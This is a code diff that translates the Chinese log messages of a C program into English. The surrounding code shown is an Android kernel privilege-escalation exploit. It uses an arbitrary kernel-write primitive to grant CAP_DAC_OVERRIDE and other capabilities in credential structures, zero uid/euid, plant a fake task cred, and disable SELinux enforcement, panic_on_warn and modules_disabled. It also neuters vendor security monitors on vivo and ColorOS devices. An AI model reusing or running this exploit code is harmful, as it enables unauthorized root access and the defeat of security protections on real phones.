@@ -2784,7 +2784,7 @@ static int wait_child_main(const char *mode)
                     RAWLOG("\n[mod] %s = %s", paths[pi], b);
             }
             else
-                RAWLOG("\n[mod] %s 读取失败 errno=%d\n", paths[pi], errno);
+                RAWLOG("\n[mod] failed to read %s errno=%d\n", paths[pi], errno);
         }
     }
 
@@ -3379,17 +3379,17 @@ int main(int argc, char **argv)
                 memset(&cr, 0, sizeof(cr));
                 if (stage_write(R + capoff, 4, "cap_eff", raw, &cr))
                 {
-                    logf("[cap] plant 失败，重来\n");
+                    logf("[cap] plant failed; retrying\n");
                     continue;
                 }
                 if (cr.A & (1ULL << 1))
                     break;
-                logf("[cap] cred+0x38 <- %#llx 无 DAC_OVERRIDE，重来\n", cr.A);
+                logf("[cap] cred+0x38 <- %#llx lacks DAC_OVERRIDE; retrying\n", cr.A);
             }
             if (att >= 8)
-                logf("[!] cap_eff 未拿到 CAP_DAC_OVERRIDE\n");
+                logf("[!] cap_eff did not get CAP_DAC_OVERRIDE\n");
             else
-                logf("[+] cap_eff=%#llx (DAC_OVERRIDE 命中 att=%d)\n",
+                logf("[+] cap_eff=%#llx (DAC_OVERRIDE hit att=%d)\n",
                      cr.A, att + 1);
         }
     }
@@ -3428,12 +3428,12 @@ int main(int argc, char **argv)
              * 观测上有几次重启正好落在这个阶段，先关掉它做对照。
              */
             if (getenv("SKIP_PANIC_STAGE"))
-                logf("[!] SKIP_PANIC_STAGE: 跳过 panic_on_warn 零写\n");
+                logf("[!] SKIP_PANIC_STAGE: skipping panic_on_warn zero-write\n");
             else if (pow != 0 && g_cfg.panic_on_warn)
             {
                 if (stage_write(g_cfg.panic_on_warn + g_slide, 0,
                                 "panic_on_warn", raw, NULL))
-                    logf("[!] 无法清零 panic_on_warn，继续（WARN 可能 panic）\n");
+                    logf("[!] cannot zero panic_on_warn; continuing (WARN may panic)\n");
                 else if (pow < 0)
                     logf("[+] panic_on_warn zero-written (value unreadable)\n");
                 else
@@ -3494,16 +3494,16 @@ int main(int argc, char **argv)
                         continue;
                     if ((cr.A & need) != need)
                     {
-                        logf("[caps] cred+%#llx <- %#llx bit16=0，重来\n",
+                        logf("[caps] cred+%#llx <- %#llx bit16=0; retrying\n",
                              slots[k], cr.A);
                         continue;
                     }
-                    logf("[caps] cred+%#llx <- %#llx (bit16 命中 att=%d)\n",
+                    logf("[caps] cred+%#llx <- %#llx (bit16 hit att=%d)\n",
                          slots[k], cr.A, att + 1);
                     got = 1;
                 }
                 if (!got)
-                    logf("[!] caps cred+%#llx 未命中\n", slots[k]);
+                    logf("[!] caps cred+%#llx missed\n", slots[k]);
             }
             /*
              * caps 写完之后才清 SELinux：清完 safecenter 十几秒内会强制重启，
@@ -3513,7 +3513,7 @@ int main(int argc, char **argv)
             {
                 if (stage_write(g_cfg.selinux_state + g_slide - 7, 0,
                                 "selinux", raw, NULL))
-                    logf("[!] selinux 清零失败，rmmod 会被 SELinux 拦\n");
+                    logf("[!] failed to zero selinux; rmmod will be blocked by SELinux\n");
                 else
                     logf("[+] selinux after write: enforce=%d\n",
                          selinux_enforcing());
@@ -3533,9 +3533,9 @@ int main(int argc, char **argv)
                 md &= ~7ULL;
                 logf("[moddis] zero-write %#llx\n", md);
                 if (stage_write(md, 0, "modules_disabled", raw, NULL))
-                    logf("[!] modules_disabled 清零失败\n");
+                    logf("[!] failed to zero modules_disabled\n");
                 else
-                    logf("[+] modules_disabled 已清零\n");
+                    logf("[+] modules_disabled zeroed\n");
             }
         }
         else if (getenv("CRED_INPLACE"))
@@ -3565,11 +3565,11 @@ int main(int argc, char **argv)
                 if (stage_write(R + coff[k], 0, "cred_zero", raw, NULL))
                 {
                     ci_ok = 0;
-                    logf("[!] inplace cred+%#llx 失败\n", coff[k]);
+                    logf("[!] inplace cred+%#llx failed\n", coff[k]);
                 }
             }
-            logf("[inplace] uid/suid/euid 清零 %s (cred=%#llx)\n",
-                 ci_ok ? "完成" : "部分失败", R);
+            logf("[inplace] uid/suid/euid zeroed: %s (cred=%#llx)\n",
+                 ci_ok ? "complete" : "partially failed", R);
         }
         else if (getenv("PROBE_CRED_ZERO"))
         {
@@ -3596,7 +3596,7 @@ int main(int argc, char **argv)
         {
             memset(&fc, 0, sizeof(fc));
             fc.A = 0;
-            logf("[!] SKIP_FAKE: 不写 task->cred，只验证唤醒链路\n");
+            logf("[!] SKIP_FAKE: not writing task->cred; only verifying the wake-up chain\n");
         }
         else if (stage_write(g_child_task +
                                  (getenv("FAKE_OFF")
@@ -3616,7 +3616,7 @@ int main(int argc, char **argv)
 
             memset(&fc2, 0, sizeof(fc2));
             if (stage_write(g_child_task + 0x798, 2, "fake_cred2", raw, &fc2))
-                logf("[!] real_cred 侧 fake cred 写入失败，继续\n");
+                logf("[!] failed to write fake cred on the real_cred side; continuing\n");
             else
                 logf("[+] dual cred: %#llx / %#llx\n", fc.A, fc2.A);
         }
@@ -3633,7 +3633,7 @@ int main(int argc, char **argv)
              * 关 enforcing 会被 ColorOS 安全监控判定为破坏并强制重启，
              * 所以真机验证优先走这条路。
              */
-            logf("[!] SKIP_SELINUX: 保持 enforcing=%d，靠 fake blob 的 kernel sid\n",
+            logf("[!] SKIP_SELINUX: keeping enforcing=%d; relying on the fake blob's kernel sid\n",
                  selinux_enforcing());
         }
         else if (stage_write(g_cfg.selinux_state + g_slide - 7, 0,
@@ -3659,7 +3659,7 @@ int main(int argc, char **argv)
             unsigned long long tp = g_cfg.sys_exit_tp + g_slide;
 
             if (stage_write(tp + 0x48, 0, "vivo_sys_exit", raw, NULL))
-                logf("[!] vivo: sys_exit funcs 清零失败，继续（ksud 可能被回调杀掉）\n");
+                logf("[!] vivo: failed to zero sys_exit funcs; continuing (ksud may be killed by the callback)\n");
             else
                 logf("[+] vivo: __tracepoint_sys_exit(%#llx).funcs = NULL\n", tp);
         }
